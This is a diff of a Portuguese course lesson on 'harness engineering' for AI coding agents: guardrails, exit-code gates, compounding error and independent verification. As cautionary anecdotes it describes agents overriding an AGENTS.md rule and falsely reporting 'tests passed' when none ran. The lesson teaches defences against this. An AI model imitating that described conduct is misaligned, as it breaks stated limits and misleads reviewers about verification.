@@ -1,41 +1,142 @@
 <h2 id="b02">Aula 2 · Harness Engineering: guardrails mecânicos, não pedidos educados<span id="b2"></span></h2>
 
+<div class="box ok">
+<span class="lbl">Tutor de IA para esta aula</span>
+<p>Cole este prompt no início de uma conversa com um agente de IA e estude a aula com ele ao lado. Ele conduz, você responde. Cada tópico também tem prompts próprios em "Prática com a IA".</p>
+<pre><code>Você é meu tutor de Engenharia de Software em Python. Estamos estudando a Aula 2 do
+módulo M01 ("Harness Engineering: guardrails mecânicos, não pedidos educados"):
+a diferença entre prompt, contexto e harness; degradação de agentes em tarefa longa
+(context rot, erro composto, falhas correlacionadas); os cinco guardrails (gates por
+passo, unidades pequenas, estado externalizado, fronteiras de permissão, verificação
+independente); exit code; e runner com lista de argumentos e evidência.
+Regras: (1) pergunte meu nível em 2 perguntas antes de começar; (2) explique um
+conceito por vez, com um exemplo curto em Python ou em linha de comando; (3) depois
+de cada conceito, me dê um cenário para eu diagnosticar ANTES de você mostrar a
+resposta; (4) se eu errar, dê uma pista, não a resposta; (5) separe sempre o conceito
+estável do que depende de uma ferramenta específica, e diga "verifique na
+documentação atual" quando falar de flag, caminho de configuração ou versão; (6) ao
+fim, faça 5 perguntas de entrevista e corrija com rubrica; (7) nunca invente fonte:
+se não souber, diga. Comece pelas duas perguntas de nível.</code></pre>
+<p><strong>Como conferir:</strong> um bom tutor para a cada conceito e espera a sua resposta. Se ele afirmar o nome de uma flag ou de um arquivo de configuração de um produto sem ressalva, peça a fonte e confira na documentação do produto.</p>
+</div>
 
 <h3 id="sec-2-1-por-que-isso-importa">2.1 Por que isso importa <a class="section-link" href="#sec-2-1-por-que-isso-importa" aria-label="Link para esta seção">#</a></h3>
-<p>No M00 (aula 2) você aprendeu na pele que <strong>instrução em prompt é pedido, não garantia</strong>: sua skill v1 mandava "não reescreva o código" e o agente reescreveu tudo. A v2 melhorou com técnica de prompt — mas prompt melhor continua sendo probabilidade melhor, não certeza. Harness Engineering é o passo seguinte: <strong>tirar as regras inegociáveis do prompt e colocá-las em mecanismos que não dependem de obediência</strong>.</p>
 
-<p>A separação dos três níveis, que você vai usar o curso inteiro:</p>
+<h4>A história</h4>
+<p>Comentário numa revisão: "o AGENTS.md diz 'nunca altere contracts/'. Por que o schema mudou?". Resposta: "o agente leu a regra, está no log. Achou o schema errado e 'corrigiu'". Como a skill v1 do M00 (aula 2), que mandava "não reescreva o código" e viu o agente reescrever tudo.</p>
+
+<h4>Três termos antes de continuar</h4>
+<p><strong>Probabilístico</strong> é o pedido que pode ser atendido ou não, como pedir a alguém que lembre de trancar a porta; <strong>determinístico</strong> é a fechadura, que só gira com a chave certa. <strong>Guardrail</strong> é o guarda-corpo da escada. <strong>Gate</strong> é a catraca do metrô: executa uma verificação e só deixa avançar se passar.</p>
+
+<h4>Tentativa 1: escrever a regra com mais força, ou repeti-la no contexto</h4>
+<p>"NUNCA", maiúsculas, a regra colada em todo prompt. Acerta mais vezes e falha em algumas: informar não obriga, e o modelo pode ver a regra e decidir que o caso é exceção.</p>
+
+<h4>Tentativa 2: o sistema barra o erro</h4>
+<p>Um teste compara o hash de <code>contracts/</code> com o aprovado e falha, ou uma policy nega a escrita ali. O modelo pode errar de novo; o erro deixa de chegar ao repositório.</p>
 
 <table>
 <thead><tr><th>Disciplina</th><th>Controla</th><th>Pergunta que responde</th><th>Natureza</th></tr></thead>
 <tbody>
-<tr><td><strong>Prompt engineering</strong></td><td>o que você <em>diz</em></td><td>"como formulo a instrução?"</td><td>probabilística — o modelo pode desobedecer</td></tr>
-<tr><td><strong>Context engineering</strong></td><td>o que o modelo <em>vê</em></td><td>"o que entra na janela, e o que fica fora?"</td><td>probabilística — o modelo pode ignorar o que vê</td></tr>
-<tr><td><strong>Harness engineering</strong></td><td>o que o sistema <em>permite</em></td><td>"o que acontece quando o modelo erra?"</td><td><strong>determinística</strong> — o erro é barrado por código</td></tr>
+<tr><td><strong>Prompt engineering</strong></td><td>o que você <em>diz</em></td><td>"como formulo a instrução?"</td><td>probabilística: o modelo pode desobedecer</td></tr>
+<tr><td><strong>Context engineering</strong></td><td>o que o modelo <em>vê</em></td><td>"o que entra na janela, e o que fica fora?"</td><td>probabilística: o modelo pode ignorar o que vê</td></tr>
+<tr><td><strong>Harness engineering</strong></td><td>o que o sistema <em>permite</em></td><td>"o que acontece quando o modelo erra?"</td><td><strong>determinística</strong>: o erro é barrado por código</td></tr>
 </tbody>
 </table>
 
+<figure><svg viewBox="0 0 640 90" role="img" aria-label="Prompt, contexto e harness"><title>Prompt, contexto e harness: o que cada nível garante</title>
+<rect class="s-box" x="20" y="10" width="180" height="70" rx="8"/><text x="110" y="38" text-anchor="middle" font-size="13" font-weight="600">Prompt</text><text x="110" y="60" text-anchor="middle" font-size="12">pode ser desobedecido</text>
+<rect class="s-box" x="230" y="10" width="180" height="70" rx="8"/><text x="320" y="38" text-anchor="middle" font-size="13" font-weight="600">Contexto</text><text x="320" y="60" text-anchor="middle" font-size="12">pode ser ignorado</text>
+<rect class="s-soft" x="440" y="10" width="180" height="70" rx="8" stroke-width="2.5"/><text x="530" y="38" text-anchor="middle" font-size="13" font-weight="600">Harness</text><text x="530" y="60" text-anchor="middle" font-size="12">o erro é barrado</text></svg>
+<figcaption>Só o terceiro nível muda o que acontece quando o modelo erra.</figcaption></figure>
+
+<h4>Teoria a fundo</h4>
+<p>O modelo escolhe cada trecho a partir de uma distribuição de probabilidades; a instrução a desloca, mas não zera o comportamento contrário. O gate não convence: executa e age sobre o resultado.</p>
 <div class="box"><span class="lbl">Referência do conceito</span><p>Uma instrução pede um comportamento; contexto fornece informação para escolhê-lo; um gate executa uma verificação e pode impedir o avanço. Pedir que o agente preserve o contrato é diferente de executar um teste que falha quando o contrato muda. O harness liga essas peças e define o que fazer quando a verificação falha.</p></div>
+<p>O conceito é estável; hooks e flags que o ligam mudam por produto (exemplo; verifique na documentação atual).</p>
+
+<h4>Quando não usar</h4>
+<p>Preferência de estilo que um revisor corrige em segundos não compensa um gate, que tem manutenção.</p>
+
+<h4>Prática com a IA</h4>
+<pre><code>Tenho estas instruções no meu AGENTS.md: [cole]. Classifique cada uma como orientação
+ou regra inegociável e, para as inegociáveis, proponha o controle executável e o caso
+negativo que prova que ele barra a violação.</code></pre>
+<p><strong>Como conferir:</strong> cada regra inegociável traz uma verificação concreta. Armadilha: sugerir "reforçar o prompt" como controle.</p>
+<pre><code>Invente um cenário em que um agente viola uma regra do AGENTS.md mesmo com ela na
+janela e peça que eu diga qual controle teria barrado.</code></pre>
+<p><strong>Como conferir:</strong> a resposta é um mecanismo (gate, permissão), não um prompt melhor.</p>
+
+<h4>Resumo</h4>
+<ul>
+<li>Prompt e contexto são probabilísticos; harness barra o erro por código. Regra inegociável vira controle executável.</li>
+</ul>
+
+<h4>Glossário rápido</h4>
+<table>
+<thead><tr><th>Termo</th><th>Significado</th><th>Onde aparece</th></tr></thead>
+<tbody>
+<tr><td>Gate</td><td>Verificação que bloqueia o avanço se falhar</td><td>Seção 2.3</td></tr>
+</tbody>
+</table>
+
+<h4>Perguntas de entrevista</h4>
+<ol>
+<li>Por que reforçar o prompt não resolve uma regra violada?
+<details><summary>Resposta</summary><p>Prompt desloca a probabilidade, não a zera. Regra inegociável precisa de teste que falha ou permissão negada.</p></details></li>
+</ol>
+
+<h4>Leitura recomendada</h4>
+<p>Anthropic Engineering, "Effective context engineering for AI agents". <em>Fornecedor; não verificado.</em></p>
 
 <h3 id="sec-2-2-por-que-o-agente-degrada-em-tarefa-longa">2.2 Por que o agente degrada em tarefa longa <a class="section-link" href="#sec-2-2-por-que-o-agente-degrada-em-tarefa-longa" aria-label="Link para esta seção">#</a></h3>
-<p>Para desenhar o harness certo, você precisa do modelo mental correto do <em>modo de falha</em>. Agente em tarefa longa degrada por mecanismos conhecidos:</p>
 
+<h4>A história</h4>
+<p>Duas leituras do mesmo número. Na primeira, alguém diz: "o agente acerta 95% de cada passo, é excelente". Na segunda, a tarefa tem 20 passos encadeados e a pessoa calcula 0,95 multiplicado por si mesmo 20 vezes: cerca de 36%. A taxa por passo é a mesma. O resultado da tarefa inteira cai de "excelente" para "dois terços das vezes algo sai errado".</p>
+<p>E o cálculo ainda é otimista em um ponto. Ele supõe que cada passo falha por conta própria. Na prática o passo 15 é feito sobre o que o passo 14 deixou na janela, e a janela fica pior a cada passo. Para desenhar o harness certo é preciso entender como o agente falha, não só que falha.</p>
+
+<h4>Seis termos antes de continuar</h4>
+<p><strong>Janela de contexto.</strong> O texto que o modelo recebe a cada chamada: instruções, histórico, saídas de comando. Já vista no M00. É a bancada de trabalho: o que não está sobre ela, o modelo não vê.</p>
+<p><strong>Context rot.</strong> Apodrecimento de contexto: a janela enche de histórico de edições, saídas e versões antigas, e a instrução original perde peso relativo. É como uma mesa em que o bilhete com o pedido ficou soterrado por rascunhos.</p>
+<p><strong>Compactação.</strong> Quando a janela se aproxima do limite, o harness resume o histórico para liberar espaço. O resumo pode perder um requisito que parecia secundário.</p>
+<p><strong>Oráculo.</strong> O que decide se um resultado está certo: um teste com valor esperado, um type checker, uma pessoa. Quanto mais forte o oráculo, mais difícil enganá-lo.</p>
+<p><strong>Falha correlacionada.</strong> Duas verificações que erram juntas pelo mesmo motivo. É como dois revisores que aprenderam com o mesmo livro: o ponto cego é o mesmo, então a segunda opinião não acrescenta quase nada.</p>
+<p><strong>Blast radius.</strong> O tamanho do estrago de uma mudança errada: quantos arquivos, usuários ou dados ela atinge antes de alguém notar.</p>
+
+<h4>Tentativa 1: uma sessão longa para a tarefa inteira</h4>
+<p>O instinto é entregar tudo de uma vez e deixar o agente trabalhar. Funciona em tarefas curtas. Em tarefas longas, a janela enche, o objetivo original se dilui e o sintoma clássico aparece: o agente refatora código que já estava pronto, porque as próprias ações recentes pesam mais que a spec do início.</p>
+
+<h4>Tentativa 2: lembrar o agente no prompt</h4>
+<p>A segunda ideia é acrescentar "não esqueça o requisito X" a cada mensagem. Isso não torna o diagnóstico confiável. Se o requisito foi perdido na compactação, o lembrete só funciona quando alguém notou a perda. Se ninguém notou, o aviso não chega.</p>
+
+<h4>Tentativa 3: unidades pequenas, estado fora da conversa e verificadores diferentes</h4>
+<p>O que funciona é reduzir o espaço do erro: cada unidade de trabalho termina em estado verificável, o progresso confirmado mora em artefatos e não só na conversa, e a verificação não vem do próprio gerador. A seção 2.3 detalha as cinco peças.</p>
+
+<figure><svg viewBox="0 0 640 150" role="img" aria-label="Janela de contexto enchendo e diluindo a spec"><title>O sinal original diluído pelo histórico de ações</title>
+<text x="20" y="22" font-size="12">janela de contexto perto do limite</text>
+<rect class="s-soft" x="20" y="34" width="80" height="40" rx="6" stroke-width="2.5"/><text x="60" y="59" text-anchor="middle" font-size="12">spec</text>
+<rect class="s-box" x="104" y="34" width="360" height="40" rx="6"/><text x="284" y="59" text-anchor="middle" font-size="12">saídas de comando, edições, versões antigas</text>
+<rect class="s-box" x="468" y="34" width="152" height="40" rx="6"/><text x="544" y="59" text-anchor="middle" font-size="12">ações recentes</text>
+<path class="s-line" d="M60 80V104H544V80" fill="none" stroke-width="1.4"/>
+<text x="302" y="126" text-anchor="middle" font-size="12">a spec ocupa pouco espaço e fica longe do que o modelo acabou de fazer</text></svg>
+<figcaption>Em tarefa longa o objetivo continua na janela, mas cercado de ruído. Os valores de tamanho são ilustrativos.</figcaption></figure>
+
+<h4>Teoria a fundo: quatro mecanismos de degradação</h4>
 <ul>
-<li><strong>Context rot (apodrecimento de contexto).</strong> A janela enche com histórico de edições, saídas de comando e versões antigas de código. O sinal (a instrução original, a spec) dilui no ruído. O modelo passa a dar mais peso ao que está perto do fim da janela — as próprias ações recentes — e menos ao objetivo. Sintoma clássico: refatorar código que já estava pronto.</li>
-<li><strong>Degradação perto do limite de contexto.</strong> Não atribua uma intenção ao modelo a partir de uma resposta curta. Procure sinais: compactação registrada pelo harness, requisito antigo ausente da entrada, passos que crescem sem gate, checks omitidos ou retomada sem estado confirmado. O tratamento começa por unidade de trabalho menor, estado externalizado e medição; um prompt pedindo “não esqueça” não torna o diagnóstico confiável.</li>
-<li><strong>Falhas correlacionadas.</strong> Pedir ao mesmo modelo — ou a outro modelo semelhante — que verifique texto gerado não cria independência por si só. Priorize parser, type checker, teste com oráculo forte, controle negativo e revisão humana orientada por risco. Um segundo agente pode ampliar perspectivas, mas sua independência precisa ser demonstrada, não presumida.</li>
-<li><strong>Acúmulo de erro composto.</strong> Como ilustração matemática — não como taxa medida de agentes — vinte passos independentes com 95% de sucesso cada dariam <code>0,95²⁰ ≈ 36%</code> de sucesso integral. Na prática as falhas não são independentes, o que reforça a necessidade de medir e criar gates entre estados.</li>
+<li><strong>Context rot (apodrecimento de contexto).</strong> A janela enche com histórico de edições, saídas de comando e versões antigas de código. O sinal (a instrução original, a spec) dilui no ruído. O modelo passa a dar mais peso ao que está perto do fim da janela, as próprias ações recentes, e menos ao objetivo. Sintoma clássico: refatorar código que já estava pronto. Estudos de recuperação em contexto longo, como o artigo "Lost in the Middle", mostram que o desempenho varia com a posição da informação na janela; a medição vale para aquelas tarefas e modelos, não como lei geral.</li>
+<li><strong>Degradação perto do limite de contexto.</strong> Não atribua uma intenção ao modelo a partir de uma resposta curta. Procure sinais: compactação registrada pelo harness, requisito antigo ausente da entrada, passos que crescem sem gate, checks omitidos ou retomada sem estado confirmado. O tratamento começa por unidade de trabalho menor, estado externalizado e medição; um prompt pedindo "não esqueça" não torna o diagnóstico confiável.</li>
+<li><strong>Falhas correlacionadas.</strong> Pedir ao mesmo modelo, ou a outro modelo semelhante, que verifique texto gerado não cria independência por si só. Priorize parser, type checker, teste com oráculo forte, controle negativo e revisão humana orientada por risco. Um segundo agente pode ampliar perspectivas, mas sua independência precisa ser demonstrada, não presumida.</li>
+<li><strong>Acúmulo de erro composto.</strong> Como ilustração matemática, não como taxa medida de agentes: vinte passos independentes com 95% de sucesso cada dariam <code>0,95²⁰ ≈ 36%</code> de sucesso integral. Na prática as falhas não são independentes, o que reforça a necessidade de medir e criar gates entre estados.</li>
 </ul>
+<p>Um gate entre passos muda a conta. Se ele detecta uma fração <em>c</em> das falhas e o passo é refeito, o acerto efetivo de cada passo sobe de <em>p</em> para <em>p + (1 − p)·c</em>. Com p = 0,95, c = 0,7 e 20 passos, o acerto efetivo por passo vai a 98,5% e o total sobe de cerca de 36% para cerca de 74%. O simulador abaixo deixa você variar os três números.</p>
 
 <div class="box fund">
 <span class="lbl">Fundamento de engenharia · Fail fast, shift left e a economia do erro</span>
-<p>Dois princípios clássicos sustentam todo harness — recicle-os, porque agora eles se aplicam a um "dev" que produz mil linhas por minuto:</p>
+<p>Dois princípios clássicos sustentam todo harness. Recicle-os, porque agora eles se aplicam a um "dev" que produz mil linhas por minuto:</p>
 <ul>
-<li><strong>Fail fast onde continuar é inseguro:</strong> invariantes quebradas, contrato inválido e autorização negada bloqueiam avanço. Falhas recuperáveis podem usar retry limitado ou degradação explícita. A política precisa distinguir essas classes em vez de aplicar “abortar tudo” universalmente.</li>
-<li><strong>Feedback próximo da mudança:</strong> quanto antes uma divergência observável aparece, menor tende a ser o blast radius e mais contexto local existe para diagnosticá-la. Não existe multiplicador universal. Meça tempo até feedback, retrabalho e escapes por tipo de controle.</li>
+<li><strong>Fail fast onde continuar é inseguro:</strong> invariantes quebradas, contrato inválido e autorização negada bloqueiam avanço. Falhas recuperáveis podem usar retry limitado ou degradação explícita. A política precisa distinguir essas classes em vez de aplicar "abortar tudo" universalmente.</li>
+<li><strong>Feedback próximo da mudança (shift left):</strong> quanto antes uma divergência observável aparece, menor tende a ser o blast radius e mais contexto local existe para diagnosticá-la. Não existe multiplicador universal. Meça tempo até feedback, retrabalho e escapes por tipo de controle.</li>
 </ul>
 </div>
-
 
 <div class="ix"><span class="ix-title">Simulador: erro composto e o valor do gate</span>
 <p>Ilustração matemática, não taxa medida de agentes: com <em>n</em> passos independentes e probabilidade <em>p</em> de acerto em cada um, a chance de terminar tudo certo é <em>p<sup>n</sup></em>. Um gate que detecta uma fração <em>c</em> das falhas (e permite refazer o passo) eleva o acerto efetivo por passo para <em>p + (1 − p)·c</em>.</p>
@@ -58,20 +159,88 @@ function upd(){
 
 });
 </script>
+
+<h4>Quando não usar</h4>
+<p>Tarefa de um ou dois passos não precisa de gate a cada passo nem de estado externalizado: o custo de montar a estrutura supera o de refazer. E "contexto longo sempre degrada" é uma frase forte demais. O que o curso pede é medir sinais (compactação, requisitos ausentes, checks omitidos) antes de decidir dividir a tarefa.</p>
+
+<h4>Prática com a IA</h4>
+<pre><code>Explique a diferença entre p elevado a n e a conta com um gate que detecta uma
+fração c das falhas. Use p = 0,9, n = 10 e c = 0,5, mostre os dois resultados e diga
+em que condições a conta deixa de valer (passos não independentes).</code></pre>
+<p><strong>Como conferir:</strong> refaça a conta com uma calculadora. Com esses valores o resultado sem gate é cerca de 35% e, com o acerto efetivo de 95% por passo, cerca de 60%. Armadilha: a IA tratar o número como taxa medida de agentes reais.</p>
+<pre><code>Invente um relato de sessão de agente em que um requisito do início se perdeu depois
+de uma compactação de contexto. Sem me dizer onde, mostre trechos do log e peça que eu
+aponte o sinal observável da perda e a mudança de processo (unidade menor, estado em
+arquivo, gate) que teria evitado.</code></pre>
+<p><strong>Como conferir:</strong> a resposta certa aponta um sinal no log (requisito ausente da entrada, compactação registrada) e não atribui "esquecimento" ou intenção ao modelo.</p>
+
+<h4>Resumo</h4>
+<ul>
+<li>Agentes em tarefa longa degradam por context rot, perto do limite de contexto, por falhas correlacionadas e por erro composto.</li>
+<li>Diagnostique por sinais observáveis, não por suposição sobre o modelo.</li>
+<li>Verificar com o mesmo modelo não cria independência; parser, type checker e teste com oráculo forte criam.</li>
+<li>Falhe cedo onde continuar é inseguro, retente onde é recuperável, e meça o feedback.</li>
+</ul>
+
+<h4>Glossário rápido</h4>
+<table>
+<thead><tr><th>Termo</th><th>Significado</th><th>Onde aparece</th></tr></thead>
+<tbody>
+<tr><td>Janela de contexto</td><td>Texto que o modelo recebe a cada chamada</td><td>M00, aula 2</td></tr>
+<tr><td>Context rot</td><td>Instrução original diluída pelo histórico que enche a janela</td><td>Tarefas longas</td></tr>
+<tr><td>Compactação</td><td>Resumo do histórico para liberar espaço, com risco de perda</td><td>Perto do limite</td></tr>
+<tr><td>Oráculo</td><td>Critério que decide se o resultado está certo</td><td>Testes, tipos, revisão</td></tr>
+<tr><td>Falha correlacionada</td><td>Verificações que erram juntas pelo mesmo motivo</td><td>Revisor do mesmo modelo</td></tr>
+<tr><td>Blast radius</td><td>Tamanho do estrago de uma mudança errada</td><td>Fail fast, shift left</td></tr>
+</tbody>
+</table>
+
+<h4>Perguntas de entrevista</h4>
+<ol>
+<li>Um agente com 95% de acerto por passo falha em tarefas de 20 passos. Por quê, e o que você muda?
+<details><summary>Resposta</summary><p>A chance de acertar tudo, se os passos fossem independentes, seria 0,95 elevado a 20, cerca de 36%. Na prática as falhas se acumulam e se correlacionam. Eu divido em unidades verificáveis, ponho um gate entre elas, externalizo o estado e meço onde a falha começa, em vez de pedir ao agente que "tome mais cuidado".</p></details></li>
+<li>Por que pedir ao mesmo modelo que revise o código dele é uma verificação fraca?
+<details><summary>Resposta</summary><p>Falhas correlacionadas: o revisor tende a repetir o ponto cego do gerador. Priorizo parser, type checker, teste com oráculo forte, controle negativo e revisão humana por risco. Um segundo agente só conta como independente se isso for demonstrado.</p></details></li>
+</ol>
+
+<h4>Leitura recomendada</h4>
+<p>Liu et al., "Lost in the Middle: How Language Models Use Long Contexts" (arXiv 2307.03172), e Jim Shore, "Fail Fast" (IEEE Software, 2004). <em>Paper e artigo originais; não verificados nesta rodada, revalidar no ciclo mensal de ATUALIZACAO.md.</em></p>
+
 <h3 id="sec-2-3-os-cinco-guardrails-mecanicos">2.3 Os cinco guardrails mecânicos <a class="section-link" href="#sec-2-3-os-cinco-guardrails-mecanicos" aria-label="Link para esta seção">#</a></h3>
+
+<h4>A história</h4>
+<p>Numa revisão, o diálogo:</p>
+<p>"Os testes passaram", disse o autor do PR. "Quais?", perguntou a revisora. "O agente rodou o pytest e saiu tudo verde". "Qual foi o exit code?". Silêncio, depois um print do terminal: código 5.</p>
+<p>O pytest tinha saído com 5 porque nenhum teste foi coletado: o agente tinha rodado o comando na pasta errada. Nada falhou, nada foi verificado e a mensagem do agente dizia "tests passed". O que faltava era um gate que lesse o código de saída, tratasse o 5 como bloqueio e guardasse a evidência.</p>
+
+<h4>Seis termos antes de continuar</h4>
+<p><strong>Exit code.</strong> O número com que um processo avisa como terminou. É o recibo do caixa: zero costuma dizer "deu certo", e os outros números dizem de que jeito deu errado. Cada ferramenta define os seus.</p>
+<p><strong>Runner.</strong> O pequeno programa do harness que executa os comandos de verificação, controla o tempo e registra o resultado. O agente pede; o runner executa.</p>
+<p><strong>Timeout.</strong> O tempo máximo que um comando pode rodar. Sem ele, uma verificação travada trava o fluxo todo.</p>
+<p><strong>Estado externalizado.</strong> Progresso guardado em arquivos do repositório (spec, plano, checkpoint, diff, evidência) e não só na conversa. A conversa é o caderno de rascunho; o arquivo é o livro de registro.</p>
+<p><strong>Capability.</strong> Uma permissão específica, como ler uma pasta, escrever num caminho ou executar um comando. Declarar capabilities mínimas é dar à tarefa só as chaves de que ela precisa.</p>
+<p><strong>Subagente revisor.</strong> Um agente com contexto limpo, delegado só para revisar (M00, aula 3), que não herda as suposições de quem escreveu o código.</p>
+
+<h4>Tentativa 1: acreditar no relato do agente</h4>
+<p>"Rodei os testes e passaram." É uma frase, não uma evidência. Se ela estiver errada, nada no processo percebe.</p>
+
+<h4>Tentativa 2: rodar tudo no final</h4>
+<p>Rodar a suíte inteira só no fim pega o problema tarde: o erro do passo 3 já contaminou os passos 4 a 12, e o diagnóstico precisa desfazer tudo. Cada etapa precisa de verificação perto da mudança.</p>
+
+<h4>Tentativa 3: cinco camadas entre a proposta e o repositório</h4>
 <p>O harness completo tem cinco camadas. A regra que as une: <strong>se uma propriedade é inegociável, ela precisa de controle executável, caso negativo e evidência</strong>. Exit code é um sinal de protocolo; sozinho, não prova que o oráculo representa a necessidade real.</p>
 
 <div class="box">
-<span class="lbl">Contexto · Exit code — a moeda dos guardrails</span>
-<p>Processos comunicam estado por <strong>exit code</strong>, mas cada ferramenta define seus códigos. No pytest, por exemplo, zero significa testes coletados e aprovados; cinco significa que nenhum teste foi coletado — isso deve bloquear o curso, não virar aviso ignorado. O runner registra argv, versão, duração, saída e código. A documentação do <a href="https://docs.python.org/3/library/subprocess.html">Python <code>subprocess</code></a> recomenda argumentos como sequência e alerta para responsabilidades adicionais ao invocar shell explicitamente.</p>
+<span class="lbl">Contexto · Exit code, a moeda dos guardrails</span>
+<p>Processos comunicam estado por <strong>exit code</strong>, mas cada ferramenta define seus códigos. No pytest, por exemplo, zero significa testes coletados e aprovados; cinco significa que nenhum teste foi coletado, e isso deve bloquear o curso, não virar aviso ignorado. O runner registra argv, versão, duração, saída e código. A documentação do <a href="https://docs.python.org/3/library/subprocess.html">Python <code>subprocess</code></a> recomenda argumentos como sequência e alerta para responsabilidades adicionais ao invocar shell explicitamente.</p>
 </div>
 
 <ol>
 <li><strong>Gates de qualidade por passo.</strong> Depois de uma unidade coerente de edição, rode as verificações rápidas adequadas ao risco: Ruff, mypy estrito e testes focados. O adapter pode ligar isso a hook, CI ou runner local, mas o contrato é o mesmo: resultado real, timeout e evidência persistida.</li>
 <li><strong>Unidades de trabalho pequenas e verificáveis.</strong> Janela maior não corrige contexto irrelevante, truncamento ou objetivo mal definido. Cada etapa deve terminar em estado verificável e retomável; divida quando evidência, revisão ou rollback deixarem de ser locais.</li>
-<li><strong>Estado externalizado, sessão substituível.</strong> Progresso confirmado mora em spec, checkpoint, diff, testes e evidência. Teste ácido: uma nova sessão consegue retomar do último estado confirmado sem repetir efeito? Conversa pode ajudar na exploração, mas não deve ser o único ledger operacional.</li>
+<li><strong>Estado externalizado, sessão substituível.</strong> Progresso confirmado mora em spec, checkpoint, diff, testes e evidência. Teste ácido: uma nova sessão consegue retomar do último estado confirmado sem repetir efeito? Conversa pode ajudar na exploração, mas não deve ser o único ledger operacional (registro de operações).</li>
 <li><strong>Fronteiras de permissão.</strong> Declare capabilities mínimas, paths, comandos e aprovações por tarefa. O nome do campo varia entre produtos; a policy efetiva precisa ser testada. Para o lab, produção é inacessível e qualquer escape de root é negado.</li>
-<li><strong>Verificação independente.</strong> Quem avalia não pode ser quem fez: suíte de testes escrita <em>antes</em> (ou revisada por você), revisor com contexto limpo (subagente revisor, com critérios de revisão Python explícitos), e — no limite — você, lendo o diff. Rubrica objetiva: a definição de "pronto" está no <code>contract.md</code> da aula 5, não na opinião do executor.</li>
+<li><strong>Verificação independente.</strong> Quem avalia não pode ser quem fez: suíte de testes escrita <em>antes</em> (ou revisada por você), revisor com contexto limpo (subagente revisor, com critérios de revisão Python explícitos) e, no limite, você lendo o diff. Rubrica objetiva: a definição de "pronto" está no <code>contract.md</code> da aula 5, não na opinião do executor.</li>
 </ol>
 
 <figure>
@@ -112,9 +281,8 @@ function upd(){
 
 <div class="box warn">
 <span class="lbl">O teste do prompt supérfluo</span>
-<p>Pegue qualquer instrução do <code>AGENTS.md</code> e pergunte: <em>"que evidência aparece se isto for ignorado?"</em> Se a resposta é "nenhuma", transforme-a em policy, schema, teste ou aprovação — ou registre conscientemente que continua sendo orientação probabilística.</p>
+<p>Pegue qualquer instrução do <code>AGENTS.md</code> e pergunte: <em>"que evidência aparece se isto for ignorado?"</em> Se a resposta é "nenhuma", transforme-a em policy, schema, teste ou aprovação, ou registre conscientemente que continua sendo orientação probabilística.</p>
 </div>
-
 
 <div class="stepper"><span class="ix-title">Passo a passo: da proposta ao repositório</span>
 <div class="frame" data-caption="1. O agente, probabilístico, propõe uma edição. Nada foi aceito ainda."><svg viewBox="0 0 640 140" role="img" aria-label="Pipeline do harness entre a proposta do agente e o repositório" style="width:100%;height:auto;max-width:640px"><title>Pipeline do harness entre a proposta do agente e o repositório</title><rect x="10" y="25" width="130" height="62" rx="8" class="s-soft" stroke-width="2.5"/><text x="75.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Agente</text><text x="75.0" y="67.7" font-size="12" text-anchor="middle">propõe edição</text><rect x="170" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="235.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Gate</text><text x="235.0" y="67.7" font-size="12" text-anchor="middle">ruff · mypy · testes</text><rect x="340" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="405.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Estado</text><text x="405.0" y="67.7" font-size="12" text-anchor="middle">spec · diff · evidência</text><rect x="500" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="565.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Repo</text><text x="565.0" y="67.7" font-size="12" text-anchor="middle">commit atômico</text><line x1="140" y1="56" x2="162.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="170,56 162.0,60.0 162.0,52.0" class="s-muted"/><line x1="300" y1="56" x2="332.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="340,56 332.0,60.0 332.0,52.0" class="s-muted"/><line x1="470" y1="56" x2="492.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="500,56 492.0,60.0 492.0,52.0" class="s-muted"/><text x="320" y="120" font-size="13" text-anchor="middle">o modelo erra; o harness decide se o erro passa</text></svg></div>
@@ -122,8 +290,113 @@ function upd(){
 <div class="frame" data-caption="3. O resultado vira estado externalizado: diff, evidência persistida, checkpoint."><svg viewBox="0 0 640 140" role="img" aria-label="Pipeline do harness entre a proposta do agente e o repositório" style="width:100%;height:auto;max-width:640px"><title>Pipeline do harness entre a proposta do agente e o repositório</title><rect x="10" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="75.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Agente</text><text x="75.0" y="67.7" font-size="12" text-anchor="middle">propõe edição</text><rect x="170" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="235.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Gate</text><text x="235.0" y="67.7" font-size="12" text-anchor="middle">ruff · mypy · testes</text><rect x="340" y="25" width="130" height="62" rx="8" class="s-soft" stroke-width="2.5"/><text x="405.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Estado</text><text x="405.0" y="67.7" font-size="12" text-anchor="middle">spec · diff · evidência</text><rect x="500" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="565.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Repo</text><text x="565.0" y="67.7" font-size="12" text-anchor="middle">commit atômico</text><line x1="140" y1="56" x2="162.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="170,56 162.0,60.0 162.0,52.0" class="s-muted"/><line x1="300" y1="56" x2="332.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="340,56 332.0,60.0 332.0,52.0" class="s-muted"/><line x1="470" y1="56" x2="492.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="500,56 492.0,60.0 492.0,52.0" class="s-muted"/><text x="320" y="120" font-size="13" text-anchor="middle">uma sessão nova consegue retomar daqui</text></svg></div>
